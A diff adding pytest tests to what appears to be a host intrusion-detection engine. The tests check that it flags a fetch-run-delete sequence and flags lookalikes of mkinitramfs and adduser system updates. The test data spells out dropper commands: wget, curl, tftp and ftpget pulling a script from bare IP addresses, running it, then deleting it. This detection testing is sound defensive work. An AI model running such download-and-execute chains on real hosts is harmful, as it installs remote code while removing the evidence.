@@ -234,3 +234,111 @@ def test_remembered_programs_are_bounded(monkeypatch):
     for i in range(200):
         host.run(1000 + i, 50, [f"/usr/bin/p{i}"])
     assert len(host.engine.graph._ran) <= 50
+
+
+# --- downloaded from a bare address, run and deleted ---------------------------------
+
+
+def fetch(host, *commands, cwd="/home/dev"):
+    host.run(100, 50, "bash")
+    for i, command in enumerate(commands):
+        host.run(101 + i, 100, command, cwd=cwd)
+    return host.engine.chains()
+
+
+@pytest.mark.parametrize(
+    "download",
+    [
+        "wget -q -O x.sh http://198.51.100.7:9087/p/x.sh",
+        "wget http://198.51.100.7/x.sh",
+        "wget 198.51.100.7/x.sh",
+        "curl -s -o x.sh http://198.51.100.7/x.sh",
+        "curl -O http://user:pw@198.51.100.7/x.sh",
+        "curl -o x.sh http://[2001:db8::7]/x.sh",
+        "busybox wget http://198.51.100.7/x.sh -O x.sh",
+        "tftp -g -l x.sh -r sh 198.51.100.7",
+        "busybox tftp -g -r x.sh 198.51.100.7",
+        "ftpget 198.51.100.7 x.sh remote.sh",
+    ],
+)
+@pytest.mark.parametrize("run", ["sh x.sh", "./x.sh"])
+def test_fetched_from_a_bare_address_run_and_deleted(download, run):
+    host = Host(ChainEngine())
+    extra = {} if run.startswith("sh") else {"exe": "/home/dev/x.sh"}
+    host.run(100, 50, "bash")
+    host.run(101, 100, download)
+    host.run(102, 100, run, **extra)
+    host.run(103, 100, "rm -f x.sh")
+    assert not any(score_event(e)["is_threat"] for _, e in host.events)
+    (chain,) = host.engine.chains()
+    names = [s.signal.name for s in chain.steps]
+    assert names == [
+        "Download from a bare address",
+        "Ran a file from a bare address",
+        "Program deleted after it ran",
+    ]
+
+
+@pytest.mark.parametrize(
+    "commands",
+    [
+        # How much software is installed, Docker's own script among it.
+        [
+            "uname -m",
+            "id -un",
+            "curl -fsSL https://get.example.com -o install.sh",
+            "sh install.sh",
+            "rm install.sh",
+        ],
+        ["curl -o x.sh http://10.0.0.5/x.sh", "sh x.sh", "rm x.sh"],
+        ["wget http://192.168.1.10:8000/x.sh", "sh x.sh", "rm x.sh"],
+        ["curl -o x.sh http://localhost:8000/x.sh", "sh x.sh", "rm x.sh"],
+        ["wget https://example.com/v1.2.3.4/x.sh", "sh x.sh", "rm x.sh"],
+        ["curl -o r.json http://198.51.100.7/r.json", "cat r.json", "rm r.json"],
+        ["curl -o x.sh http://198.51.100.7/x.sh", "sh x.sh"],
+        ["curl http://198.51.100.7/health", "sh x.sh", "rm x.sh"],
+    ],
+)
+def test_ordinary_downloads(commands):
+    assert fetch(Host(ChainEngine()), *commands) == []
+
+
+# --- what updates of the system do -----------------------------------------------------
+
+MKINITRAMFS = "chmod 755 /var/tmp/mkinitramfs_CM9FZZ"
+RSYSLOG = "/usr/bin/perl /usr/sbin/adduser syslog adm"
+
+
+def updating(command, exe, **event):
+    argv = command.split()
+    comm = "adduser" if "adduser" in command else "chmod"
+    event = {"uid": 0, "comm": comm, "exe": exe, "cwd": "/", **event}
+    return verdict(*argv, **event)["is_threat"]
+
+
+def test_system_updates_are_ordinary():
+    assert not updating(MKINITRAMFS, "/usr/bin/chmod")
+    assert not updating(RSYSLOG, "/usr/bin/perl")
+
+
+@pytest.mark.parametrize(
+    "command, exe, event",
+    [
+        (MKINITRAMFS, "/usr/bin/chmod", {"uid": 1000}),
+        (MKINITRAMFS, "/home/ann/chmod", {}),
+        (MKINITRAMFS, "/usr/bin/chmod", {"args_partial": True}),
+        (MKINITRAMFS + "/x", "/usr/bin/chmod", {}),
+        (MKINITRAMFS + " /tmp/x", "/usr/bin/chmod", {}),
+        (MKINITRAMFS.replace("755", "4755"), "/usr/bin/chmod", {}),
+        (RSYSLOG.replace("syslog", "ann"), "/usr/bin/perl", {}),
+        (RSYSLOG.replace("adm", "sudo"), "/usr/bin/perl", {}),
+        (RSYSLOG, "/tmp/perl", {}),
+    ],
+)
+def test_what_only_looks_like_an_update_is_reported(command, exe, event):
+    assert updating(command, exe, **event)
+
+
+def test_running_from_the_directory_of_mkinitramfs_is_still_reported():
+    exe = "/var/tmp/mkinitramfs_CM9FZZ/x"
+    assert verdict(exe, exe=exe, uid=0)["is_threat"]
